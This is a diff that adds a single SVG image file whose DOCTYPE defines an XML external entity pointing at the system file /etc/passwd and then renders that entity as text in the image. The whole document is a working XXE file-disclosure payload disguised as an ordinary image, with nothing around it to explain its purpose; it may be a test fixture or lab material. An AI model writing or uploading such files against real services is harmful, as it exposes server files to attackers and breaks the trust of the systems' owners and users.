@@ -1,0 +1,1 @@
+<?xml version="1.0"?><!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><svg xmlns="http://www.w3.org/2000/svg" width="600" height="120"><rect width="600" height="120" fill="white"/><text x="5" y="70" font-size="22" font-family="monospace" fill="black">&xxe;</text></svg>
